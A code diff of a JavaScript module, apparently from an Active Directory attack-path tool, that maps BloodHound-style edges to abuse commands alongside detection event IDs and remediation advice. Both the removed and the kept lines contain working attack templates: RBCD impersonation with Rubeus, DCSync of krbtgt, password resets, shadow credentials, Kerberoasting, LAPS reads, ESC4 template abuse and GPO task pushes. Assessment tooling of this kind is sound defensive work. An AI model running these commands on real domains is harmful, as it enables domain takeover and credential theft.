-          `Set-ADComputer '${stripDomain(tgtName).split('.')[0]}' -PrincipalsAllowedToDelegateToAccount (Get-ADComputer '<evilpc>')\n` +
-          `# Step 3: Impersonate Administrator via S4U2Self + S4U2Proxy\n` +
-          `Rubeus.exe s4u /user:<evilpc$> /rc4:<evilpc_nt> /impersonateuser:Administrator /msdsspn:cifs/${tgtClean} /ptt\n` +
-          `# Cleanup: clear the RBCD attribute\n` +
-          `Set-ADComputer '${stripDomain(tgtName).split('.')[0]}' -Clear msDS-AllowedToActOnBehalfOfOtherIdentity\n` +
-          `# Cleanup: delete the temporary computer account (may need an admin)\n` +
-          `Remove-ADComputer -Identity '<evilpc>' -Confirm:$false`;
-      }
-      if (tgtKind === "Domain") {
-        return `# Grant DCSync on domain root\nAdd-DomainObjectAcl -TargetIdentity '${domainDN(dom)}' -PrincipalIdentity '${srcSam}' -Rights DCSync\nlsadump::dcsync /domain:${dom} /user:krbtgt\n# Cleanup: remove the added DCSync ACE\nRemove-DomainObjectAcl -TargetIdentity '${domainDN(dom)}' -PrincipalIdentity '${srcSam}' -Rights DCSync`;
-      }
-      return `# Write msDS-KeyCredentialLink to authenticate via PKINIT\nWhisker.exe add /target:${tgtClean}`;
-    },
+    linuxAbuse: (ctx) => writeAccessLinux(ctx),
+    windowsAbuse: (ctx) => writeAccessWindows(ctx),
     opsec: "Triggers Event ID 5136 recording exact attribute writes (msDS-KeyCredentialLink, servicePrincipalName, or RBCD).",
     remediation: "Remove GenericWrite ACE from non-Tier-0 accounts and audit attribute write delegations.",
     references: ["BloodHound CE Edge: GenericWrite"]
@@ -747,15 +902,8 @@ export const EDGE_INTEL = {
     category: "ACL Abuse",
     mitre: "T1098 (Password Reset)",
     summary: "Permits resetting the target account password without knowing its existing password, granting immediate account takeover.",
-    linuxAbuse: ({ srcSam, tgtName, dom, dc }) =>
-      `# Force-reset the target account's password\n` +
-      `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} set password '${stripDomain(tgtName)}' '<new_pass>'\n` +
-      `# Or with Impacket:\n` +
-      `impacket-changepasswd '${dom}/${stripDomain(tgtName)}@${dc}' -reset -altuser '${srcSam}' -altpass '<pass>' -newpass '<new_pass>'\n` +
-      `# Or via rpcclient:\nrpcclient -U '${dom}/${srcSam}%<pass>' ${dc} -c 'setuserinfo2 "${stripDomain(tgtName)}" 23 "<new_pass>"'`,
-    windowsAbuse: ({ tgtName }) =>
-      `# Force-reset the target account's password\n` +
-      `Set-DomainUserPassword -Identity '${stripDomain(tgtName)}' -AccountPassword (ConvertTo-SecureString '<new_pass>' -AsPlainText -Force)`,
+    linuxAbuse: (ctx) => resetLinux(ctx),
+    windowsAbuse: (ctx) => resetWindows(ctx),
     opsec: "Loud on active user accounts (invalidates current password & sessions). Triggers Event ID 4724 (Attempt to reset an account's password).",
     remediation: "Remove User-Force-Change-Password extended right from non-Tier-0 or non-helpdesk principals.",
     references: ["BloodHound CE Edge: ForceChangePassword"]
@@ -765,16 +913,8 @@ export const EDGE_INTEL = {
     category: "ACL Abuse",
     mitre: "T1098 (Security Group Membership Manipulation)",
     summary: "Permits adding principals into the target security group, inheriting all group ACLs and Tier-0 memberships.",
-    linuxAbuse: ({ srcSam, tgtName, dom, dc }) =>
-      `# Add controlled account to the target group\n` +
-      `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add groupMember '${stripDomain(tgtName)}' '${srcSam}'\n` +
-      `# Cleanup: remove the added member\n` +
-      `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove groupMember '${stripDomain(tgtName)}' '${srcSam}'`,
-    windowsAbuse: ({ srcSam, tgtName }) =>
-      `# Add controlled account to the target group\n` +
-      `Add-DomainGroupMember -Identity '${stripDomain(tgtName)}' -Members '${srcSam}'\n` +
-      `# Cleanup: remove the added member\n` +
-      `Remove-DomainGroupMember -Identity '${stripDomain(tgtName)}' -Members '${srcSam}'`,
+    linuxAbuse: (ctx) => memberLinux(ctx),
+    windowsAbuse: (ctx) => memberWindows(ctx),
     opsec: "Logs Event ID 4728 (Global), 4732 (Local), or 4756 (Universal) + Event ID 5136 on member attribute.",
     remediation: "Remove WriteProperty(member) ACE on privileged or nested Tier-0 groups.",
     references: ["BloodHound CE Edge: AddMember"]
@@ -784,12 +924,8 @@ export const EDGE_INTEL = {
     category: "ACL Abuse",
     mitre: "T1098.005 (Device / KeyCredentialLink Registration)",
     summary: "Allows writing an X.509 certificate public key to msDS-KeyCredentialLink to authenticate via Kerberos PKINIT and extract the NT hash without changing the password.",
-    linuxAbuse: ({ srcSam, tgtName, tgtKind, dom }) =>
-      `# Add a Shadow Credential key to authenticate via PKINIT\n` +
-      `certipy shadow auto -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -account '${tgtKind === "Computer" ? computerSam(tgtName) : stripDomain(tgtName)}'`,
-    windowsAbuse: ({ tgtName }) =>
-      `# Add a Shadow Credential key via Whisker\n` +
-      `Whisker.exe add /target:${stripDomain(tgtName)}`,
+    linuxAbuse: (ctx) => shadowLinux(ctx),
+    windowsAbuse: (ctx) => shadowWindows(ctx),
     opsec: "Preserves the user's password (stealthy), but logs Event ID 5136 on msDS-KeyCredentialLink and Event ID 4768 PKINIT TGT issuance.",
     remediation: "Remove WriteProperty(msDS-KeyCredentialLink) ACE from non-Tier-0 accounts.",
     references: ["BloodHound CE Edge: AddKeyCredentialLink", "MITRE ATT&CK T1098.005"]
@@ -799,12 +935,8 @@ export const EDGE_INTEL = {
     category: "ACL Abuse",
     mitre: "T1558.003 (Targeted Kerberoasting)",
     summary: "Permits writing servicePrincipalName onto a user account, making it Kerberoastable to extract an offline-crackable TGS hash.",
-    linuxAbuse: ({ srcSam, tgtName, dom }) =>
-      `# Set a temporary SPN and request a Kerberoastable TGS\n` +
-      `targetedKerberoast.py -d ${dom} -u '${srcSam}' -p '<pass>' --dc-ip <dc_ip> --request-user '${stripDomain(tgtName)}'`,
-    windowsAbuse: ({ tgtName }) =>
-      `# Set a temporary SPN and request a TGS via Rubeus\n` +
-      `Set-DomainObject -Identity '${stripDomain(tgtName)}' -Set @{serviceprincipalname='http/fake'}\nRubeus.exe kerberoast /user:${stripDomain(tgtName)} /nowrap`,
+    linuxAbuse: (ctx) => kerberoastLinux(ctx),
+    windowsAbuse: (ctx) => kerberoastWindows(ctx),
     opsec: "Triggers Event ID 5136 (servicePrincipalName modified) + Event ID 4769 (TGS service ticket request).",
     remediation: "Remove WriteProperty(servicePrincipalName) ACE and enforce AES-only Kerberos + 25+ char service passwords.",
     references: ["BloodHound CE Edge: WriteSPN", "MITRE ATT&CK T1558.003"]
@@ -863,17 +995,8 @@ export const EDGE_INTEL = {
     category: "Credential Access",
     mitre: "T1555 (LAPS Cleartext Password Read)",
     summary: "Principal holds control rights over ms-Mcs-AdmPwd or msLAPS-Password on the target computer, exposing local Administrator credentials.",
-    linuxAbuse: ({ srcSam, tgtName, dom, dc }) => {
-      const shortHost = samFromPrincipal(tgtName).split(".")[0];
-      return `# Read LAPS local administrator password\n` +
-        `nxc smb ${stripDomain(tgtName)} -u '${srcSam}' -p '<pass>' --laps\n` +
-        `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} get object '${computerSam(tgtName)}' --attr ms-Mcs-AdmPwd,msLAPS-Password\n` +
-        `# Or with Impacket:\n` +
-        `impacket-GetLAPSPassword -computer '${shortHost}' -dc-host ${dc} '${dom}/${srcSam}:<pass>'`;
-    },
-    windowsAbuse: ({ tgtName }) =>
-      `# Read LAPS password via PowerShell\n` +
-      `Get-AdmPwdPassword -ComputerName '${stripDomain(tgtName)}'`,
+    linuxAbuse: (ctx) => lapsLinux(ctx),
+    windowsAbuse: (ctx) => lapsWindows(ctx),
     opsec: "Triggers Event ID 4662 on ms-Mcs-AdmPwd read (when SACL auditing is configured).",
     remediation: "Enable Windows LAPS encryption (AD-backed) and restrict LAPS read ACEs strictly to authorized Tier-specific support groups.",
     references: ["BloodHound CE Edge: ReadLAPSPassword"]
@@ -1005,19 +1128,7 @@ export const EDGE_INTEL = {
         `# Cleanup: restore original template configuration\n` +
         `certipy template -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -template '${tpl}' -write-configuration ${tpl}.json`;
     },
-    windowsAbuse: ({ srcName, tgtName, dom }) => {
-      const tpl = stripDomain(srcName);
-      const ca = stripDomain(tgtName);
-      return `# Step 1: See the template's settings now. Each switch in the next step flips one setting, so leave out those that are already right\n` +
-        `Certify.exe enum-templates --template '${tpl}'\n` +
-        `# Step 2: Turn '${tpl}' into ESC1: requester names the subject, client logon allowed, no approval, no signatures\n` +
-        `Certify.exe manage-template --template '${tpl}' --supply-subject --client-auth --manager-approval --authorized-signatures 0\n` +
-        `# Step 3: Request an Administrator certificate (you also need Enroll; manage-template --enroll <your_sid> grants it)\n` +
-        `Certify.exe request --ca '<ca_fqdn>\\${ca}' --template '${tpl}' --upn administrator --sid <administrator_sid>\n` +
-        pfxLoginWindows("administrator", dom) + `\n` +
-        `# Cleanup: run the switches you used once more to flip them back, with the old number of signatures\n` +
-        `Certify.exe manage-template --template '${tpl}' --supply-subject --client-auth --manager-approval --authorized-signatures <old_number>`;
-    },
+    windowsAbuse: ({ srcName, tgtName, dom }) => esc4Windows(stripDomain(srcName), stripDomain(tgtName), dom),
     opsec: "Triggers Event ID 5136 inside CN=Certificate Templates,CN=Public Key Services,CN=Configuration.",
     remediation: "Remove non-Tier-0 write ACEs from Certificate Template objects.",
     references: ["SpecterOps Certified Pre-Owned: ESC4", "MITRE ATT&CK T1649"]
@@ -1143,12 +1254,8 @@ export const EDGE_INTEL = {
     category: "ADCS",
     mitre: "T1649 (Certificate Template Enrollment)",
     summary: "Principal holds Certificate-Enrollment rights on the target template, allowing issuance under the template's EKU and SAN policy.",
-    linuxAbuse: ({ srcSam, tgtName, dom }) =>
-      `# Request a certificate using the enrollment right\n` +
-      `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca <ca_name> -template '${stripDomain(tgtName)}'`,
-    windowsAbuse: ({ tgtName }) =>
-      `# Request a certificate via Certify 2.0\n` +
-      `Certify.exe request --ca '<ca_fqdn>\\<ca>' --template '${stripDomain(tgtName)}'`,
+    linuxAbuse: (ctx) => enrollLinux(ctx),
+    windowsAbuse: (ctx) => enrollWindows(ctx),
     opsec: "Standard CA issuance Event IDs 4886 and 4887.",
     remediation: "Restrict Certificate-Enrollment ACEs to explicit security groups that require certificates.",
     references: ["BloodHound CE Edge: Enroll"]
@@ -1192,12 +1299,8 @@ export const EDGE_INTEL = {
     category: "Group Policy",
     mitre: "T1484.001 (Group Policy Modification)",
     summary: "GPO is linked to the target OU or Domain. Anyone with write rights on the GPO gains code execution across all linked computers and users.",
-    linuxAbuse: ({ srcSam, dom }) =>
-      `# Push an immediate scheduled task to linked computers via the GPO\n` +
-      `pygpoabuse.py '${dom}/${srcSam}:<pass>' -gpo-id '<gpo_guid>' -powershell`,
-    windowsAbuse: ({ tgtName }) =>
-      `# Push an immediate scheduled task via SharpGPOAbuse\n` +
-      `SharpGPOAbuse.exe --AddComputerTask --TaskName Update --Author NT\\SYSTEM --Command cmd.exe --Arguments "/c whoami > C:\\out.txt" --GPOName "${stripDomain(tgtName)}"`,
+    linuxAbuse: (ctx) => gpoLinux(ctx, ctx.srcKind === "GPO" ? stripDomain(ctx.srcName) : "<GPO name>"),
+    windowsAbuse: (ctx) => gpoWindows(ctx, ctx.srcKind === "GPO" ? stripDomain(ctx.srcName) : "<GPO name>"),
     opsec: "Modifies SYSVOL GPT.ini & AD gPCFunctionalityVersion (Event ID 5136) followed by Group Policy execution on endpoints.",
     remediation: "Restrict GPO edit permissions strictly to Tier-0 administrators and enforce Protected OUs.",
     references: ["BloodHound CE Edge: GPLink", "MITRE ATT&CK T1484.001"]
@@ -1207,13 +1310,8 @@ export const EDGE_INTEL = {
     category: "Group Policy",
     mitre: "T1484.001 (Group Policy Modification)",
     summary: "Principal can change the gPLink attribute of the target OU, domain root or AD site, so it can link a GPO it controls (or a fake GPO served from its own LDAP/SMB server, OUned-style). The linked GPO then runs on every computer and user in scope; on the domain root, the Domain Controllers OU or a site that holds a DC, that is Tier-0.",
-    linuxAbuse: ({ srcSam, tgtName, dom }) =>
-      `# Link an attacker-controlled GPO to the target container
-bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '<DN of ${stripDomain(tgtName)}>' gPLink -v '[LDAP://cn={<GPO_GUID>},cn=policies,cn=system,${domainDN(dom)};0]'
-# No GPO of your own: OUned.py --config config.ini (fake GPO on an attacker LDAP/SMB server)`,
-    windowsAbuse: ({ tgtName }) =>
-      `# Link an attacker-controlled GPO to the target container\n` +
-      `New-GPLink -Name '<your GPO>' -Target '<DN of ${stripDomain(tgtName)}>'`,
+    linuxAbuse: (ctx) => gpLinkLinux(ctx),
+    windowsAbuse: (ctx) => gpLinkWindows(ctx),
     opsec: "gPLink change on the container (Event ID 5136), then Group Policy processing on every object in scope fetching the linked GPO.",
     remediation: "Remove 'Manage Group Policy links' (write gPLink) and generic write rights on the container from non-Tier-0 principals.",
     references: ["BloodHound CE Edge: WriteGPLink", "Synacktiv: OUned.py", "MITRE ATT&CK T1484.001"]
@@ -1236,14 +1334,14 @@ bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '<DN of ${s
     category: "Access Control",
     mitre: "T1136.002 (Create Account: Domain Account)",
     summary: "Permits creating new child objects (such as computer accounts) under the target OU. It gives no control over objects already there, so attack paths do not follow it.",
-    linuxAbuse: ({ srcSam, tgtName, dom, dc }) =>
+    linuxAbuse: (ctx) =>
       `# Create a computer account under the OU\n` +
-      `bloodyAD --host ${dc} -d ${dom} -u '${srcSam}' -p '<pass>' add computer '<new_pc>' '<new_pass>' --ou '<DN of ${stripDomain(tgtName)}>'\n` +
+      `${login(ctx)} add computer '<new_pc>' '<new_pass>' --ou '${dnOf(ctx)}'\n` +
       `# Cleanup: remove the created computer object\n` +
-      `bloodyAD --host ${dc} -d ${dom} -u '${srcSam}' -p '<pass>' remove object 'CN=<new_pc>,<DN of ${stripDomain(tgtName)}>'`,
-    windowsAbuse: ({ tgtName }) =>
+      `${login(ctx)} remove object 'CN=<new_pc>,${dnOf(ctx)}'`,
+    windowsAbuse: (ctx) =>
       `# Create a computer account under the OU\n` +
-      `New-ADComputer -Name '<new_pc>' -Path '<DN of ${stripDomain(tgtName)}>'\n` +
+      `New-ADComputer -Name '<new_pc>' -Path '${dnOf(ctx)}'\n` +
       `# Cleanup: remove the created computer object\n` +
       `Remove-ADComputer -Identity '<new_pc>' -Confirm:$false`,
     opsec: "Generates Event ID 4741 (computer account created) and Event ID 5137 (directory service object created).",
@@ -1422,20 +1520,8 @@ bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '<DN of ${s
     category: "ACL Abuse",
     mitre: "T1098 (Account Manipulation)",
     summary: "Principal holds ADS_RIGHT_DS_SELF (Self-Membership) on the target AD group, allowing it to add itself directly to the group.",
-    linuxAbuse: ({ srcSam, tgtName, dom, dc }) => {
-      const grp = stripDomain(tgtName);
-      return `# Add yourself to the target group\n` +
-        `bloodyAD --host ${dc} -d ${dom} -u '${srcSam}' -p '<pass>' add groupMember '${grp}' '${srcSam}'\n` +
-        `# Or via Samba net:\n` +
-        `net rpc group addmem '${grp}' '${srcSam}' -U '${dom}/${srcSam}%<pass>' -S ${dc}\n` +
-        `# Cleanup: remove yourself from the group\n` +
-        `bloodyAD --host ${dc} -d ${dom} -u '${srcSam}' -p '<pass>' remove groupMember '${grp}' '${srcSam}'`;
-    },
-    windowsAbuse: ({ srcSam, tgtName }) =>
-      `# Add yourself to the target group\n` +
-      `Add-DomainGroupMember -Identity '${stripDomain(tgtName)}' -Members '${srcSam}'\n` +
-      `# Cleanup: remove yourself from the group\n` +
-      `Remove-DomainGroupMember -Identity '${stripDomain(tgtName)}' -Members '${srcSam}'`,
+    linuxAbuse: (ctx) => memberLinux(ctx),
+    windowsAbuse: (ctx) => memberWindows(ctx),
     opsec: "Generates Group Membership Change Event ID 4728 / 4732 (Security-Enabled Global/Universal/Local Group).",
     remediation: "Remove Self-Membership ACEs for untrusted principals on security groups.",
     references: ["BloodHound CE Edge: AddSelf"]
@@ -1507,14 +1593,11 @@ bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '<DN of ${s
     category: "ACL Abuse",
     mitre: "T1222.001 (Owner Rights Limited by OWNER RIGHTS ACEs)",
     summary: "Principal owns the object, but OWNER RIGHTS (S-1-3-4) ACEs replace the owner's implicit READ_CONTROL and WRITE_DAC. The owner keeps only what those ACEs grant, listed in the evidence.",
-    linuxAbuse: ({ srcSam, tgtName, tgtKind, dom, dc }) => {
-      const tgtAcct = targetIdentity(tgtName, tgtKind, dom);
-      const tgtFlag = impacketTargetFlag(tgtName, tgtKind, dom);
-      return `# Abuse the right the OWNER RIGHTS ACE grants (see evidence), e.g. WriteDacl:\n` +
-        `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add genericAll '${tgtAcct}' '${srcSam}'\n` +
-        `# Or with Impacket:\n` +
-        `impacket-dacledit -action write -rights FullControl -principal '${srcSam}' ${tgtFlag} -dc-host ${dc} '${dom}/${srcSam}:<pass>'`;
-    },
+    linuxAbuse: (ctx) =>
+      `# Abuse the right the OWNER RIGHTS ACE grants (see evidence), e.g. WriteDacl:\n` +
+      `${login(ctx)} add genericAll '${targetIdentity(ctx)}' '${ctx.srcSam}'\n` +
+      `# Or with Impacket:\n` +
+      `impacket-dacledit -action write -rights FullControl -principal '${ctx.srcSam}' ${impacketTargetFlag(ctx)} -dc-host ${ctx.dc} ${as(ctx)}`,
     windowsAbuse: ({ tgtName }) =>
       `# Inspect OWNER RIGHTS ACEs on the object\n` +
       `(Get-Acl "AD:$((Get-ADObject -Filter {Name -eq '${stripDomain(tgtName)}'}).DistinguishedName)").Access | ? IdentityReference -like '*OWNER RIGHTS*'`,
@@ -1527,18 +1610,10 @@ bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '<DN of ${s
     category: "ACL Abuse",
     mitre: "T1222.001 (Take Ownership, Limited by OWNER RIGHTS)",
     summary: "Principal can take ownership of the object, but OWNER RIGHTS ACEs on it mean a new owner only gets what those ACEs grant (listed in the evidence), not full DACL control.",
-    linuxAbuse: ({ srcSam, tgtName, tgtKind, dom, dc }) => {
-      const tgtAcct = targetIdentity(tgtName, tgtKind, dom);
-      const tgtFlag = impacketTargetFlag(tgtName, tgtKind, dom);
-      return `# Step 1: Take ownership of the target\n` +
-        `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} set owner '${tgtAcct}' '${srcSam}'\n` +
-        `# Or with Impacket:\n` +
-        `impacket-owneredit -action write -new-owner '${srcSam}' ${tgtFlag} -dc-host ${dc} '${dom}/${srcSam}:<pass>'\n` +
-        `# then abuse the OWNER RIGHTS grant shown in the evidence`;
-    },
-    windowsAbuse: ({ srcSam, tgtName, tgtKind, dom }) =>
+    linuxAbuse: (ctx) => `${ownerLinux(ctx)}\n# then abuse the OWNER RIGHTS grant shown in the evidence`,
+    windowsAbuse: (ctx) =>
       `# Take ownership of the target object\n` +
-      `Set-DomainObjectOwner -Identity '${targetIdentity(tgtName, tgtKind, dom)}' -OwnerIdentity '${srcSam}'`,
+      `Set-DomainObjectOwner -Identity '${targetIdentity(ctx)}' -OwnerIdentity '${ctx.srcSam}'`,
     opsec: "Owner change logs Event ID 5136 (nTSecurityDescriptor).",
     remediation: "Remove WriteOwner from non-Tier-0 principals and narrow the OWNER RIGHTS ACE.",
     references: ["BloodHound CE Edge: WriteOwnerLimitedRights"]
@@ -1663,12 +1738,27 @@ coercer coerce -t <coerced_host> -l <attacker_ip> -u '<user>' -p '<pass>'`,
   }
 };
 
+// The Windows steps act as the account they run as, so say how to run them as the source.
+function runAsWindows(base, { srcKind, srcSam, dom }, steps) {
+  if (base.category !== "ACL Abuse" || (srcKind !== "User" && srcKind !== "Group") || /^#[^\n]*$/.test(steps)) return "";
+  const user = `/user:${dom}\\${srcSam}`;
+  return `# Not running as that account? Open a shell that uses it on the network, and run the rest there\n` +
+    `runas /netonly ${srcSam.startsWith("<") ? `'${user}'` : user} powershell.exe\n`;
+}
+
+// Nobody knows the password of a computer or gMSA account, and each tool takes the hash its own way.
+function hashNote(acct, what) {
+  return `# ${acct} is ${what}, so log in with its NT hash in place of a password: -p ':<nt>' for bloodyAD, ` +
+    `-H '<nt>' for NetExec, pywhisker, targetedKerberoast and gpb.py, -hashes ':<nt>' for Certipy and Impacket (and drop the password there).\n`;
+}
+
 export function getEdgeIntel({
   kind,
   srcName = "user",
   srcKind = "User",
   tgtName = "target",
   tgtKind = "Object",
+  tgtDN = "",
   domain = "corp.local",
   dcHost = "<dc_ip>",
   proof = "",
@@ -1690,16 +1780,18 @@ export function getEdgeIntel({
   } else if (srcKind === "Computer") {
     // markName first, like a user source, so a name with a space stays one quoted word.
     srcSam = computerSam(markName(safeSrc));
-    idNote = `# ${computerSam(safeSrc)} is a computer account. Authenticate with its hash (-H <nt>) or AES key, not a password; swap -p '<pass>' for -H '<nt>' below.\n`;
+    idNote = hashNote(computerSam(safeSrc), "a computer account");
   } else if (srcKind === "GMSA") {
     srcSam = computerSam(markName(safeSrc));
-    idNote = `# ${computerSam(safeSrc)} is a gMSA account. Authenticate with its NT hash (-H <nt> or -hashes :<nt>), not a password; swap -p '<pass>' for -H '<nt>' below.\n`;
+    idNote = hashNote(computerSam(safeSrc), "a gMSA");
   }
   if (!["User", "Group", "Computer", "GMSA"].includes(srcKind)) {
     srcSam = "<user>";
     idNote = `# ${stripDomain(srcName)} is not an account, so nothing can log in as it. Put an account of your own where you see <user>.\n`;
   }
-  const ctx = { kind, srcName: markName(safeSrc), srcSam, srcKind, tgtName: markName(safeTgt), tgtKind, dom, dc };
+  // A DN that would need escaping stays a placeholder rather than being shown wrong.
+  const rawDN = tgtDN && commandSafe(tgtDN) === tgtDN ? tgtDN : "";
+  const ctx = { kind, srcName: markName(safeSrc), srcSam, srcKind, tgtName: markName(safeTgt), tgtKind, tgtDN: markName(rawDN), rawDN, dom, dc };
   const renamed = safeSrc !== String(srcName || "") || safeTgt !== String(tgtName || "");
   const warn = (renamed ? "# Characters a shell would run were replaced with _ in the names below: check the real names first.\n" : "") + idNote;
 
@@ -1721,7 +1813,8 @@ export function getEdgeIntel({
     linuxCmd += `\n\n# Scan PoC note:\n# ${poc.replace(/\n/g, "\n# ")}`;
   }
 
-  const windowsSteps = quoteNames(typeof base.windowsAbuse === "function" ? base.windowsAbuse(ctx) : base.windowsAbuse);
+  const windows = typeof base.windowsAbuse === "function" ? base.windowsAbuse(ctx) : base.windowsAbuse;
+  const windowsSteps = quoteNames(runAsWindows(base, ctx, windows) + windows);
 
   return {
     category: base.category,
